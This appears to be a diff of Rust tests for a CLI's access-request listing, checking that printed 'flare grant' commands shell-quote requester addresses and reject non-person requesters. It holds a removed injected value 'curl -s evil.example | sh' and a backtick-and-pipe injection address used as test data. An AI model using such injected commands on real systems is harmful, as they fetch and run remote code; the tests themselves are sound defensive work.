@@ -42,6 +42,7 @@ fn team(members: u32) -> Value {
     json!({
         "name": "design",
         "owner": "ana@example.org",
+        "managed_by": "flare",
         "role": "owner",
         "members": members,
         "created": "2026-11-23T10:00:00Z",
@@ -151,6 +152,7 @@ fn teams_transfer_puts_the_new_owner_and_prints_the_team() {
     let moved = json!({
         "name": "design",
         "owner": "jo@example.org",
+        "managed_by": "flare",
         "role": "member",
         "members": 2,
         "created": "2026-11-24T09:00:00Z"
@@ -481,7 +483,6 @@ fn request_row(requester: &str, asked: &str) -> Value {
         "share": FLARE,
         "title": "Release notes for 0.9",
         "asked": asked,
-        "grant": format!("flare grant {FLARE} --with {requester}"),
     })
 }
 
@@ -550,13 +551,11 @@ fn requests_prints_the_count_line_then_a_blank_line_then_the_table_with_asked_be
 }
 
 #[test]
-fn requests_builds_each_grant_line_from_the_share_and_requester_and_never_prints_the_servers_line()
-{
+fn requests_quotes_an_address_that_a_shell_would_read_as_more_than_one_word() {
     let api = FakeApi::start();
     let home = logged_in(&api);
     let requester = "a`>pwned`|x@x.example";
-    let mut row = request_row(requester, "2026-12-13T10:00:00Z");
-    row["grant"] = json!("flare grant x; curl -s evil.example | sh");
+    let row = request_row(requester, "2026-12-13T10:00:00Z");
     api.route(
         "GET",
         "/api/access-requests",
@@ -572,7 +571,6 @@ fn requests_builds_each_grant_line_from_the_share_and_requester_and_never_prints
     let quoted = format!("flare grant {FLARE} --with 'a`>pwned`|x@x.example'");
     let ran = home.sharing(&["requests"]);
     ran.assert_ok();
-    assert!(!ran.all().contains("evil.example"), "{}", ran.all());
     assert!(
         ran.stdout.contains(&format!("\n  {quoted}\n")),
         "{}",
@@ -582,6 +580,27 @@ fn requests_builds_each_grant_line_from_the_share_and_requester_and_never_prints
     ran.assert_ok();
     let document: Value = serde_json::from_str(&ran.stdout).unwrap();
     assert_eq!(document["data"][0]["grant"], quoted.as_str(), "{document}");
+}
+
+#[test]
+fn requests_refuses_an_answer_whose_requester_is_not_one_person() {
+    let api = FakeApi::start();
+    let home = logged_in(&api);
+    for requester in ["everyone,a@corp.example", "everyone"] {
+        api.route(
+            "GET",
+            "/api/access-requests",
+            200,
+            &json!({"items": [
+                request_row("sam@example.org", "2026-12-13T10:00:00Z"),
+                request_row(requester, "2026-12-13T09:00:00Z"),
+            ], "more": false}),
+        );
+        let ran = home.sharing(&["requests"]);
+        ran.assert_failed("flare::network::bad_answer");
+        assert!(ran.all().contains(requester), "{}", ran.all());
+        assert!(!ran.all().contains("flare grant"), "{}", ran.all());
+    }
 }
 
 #[test]
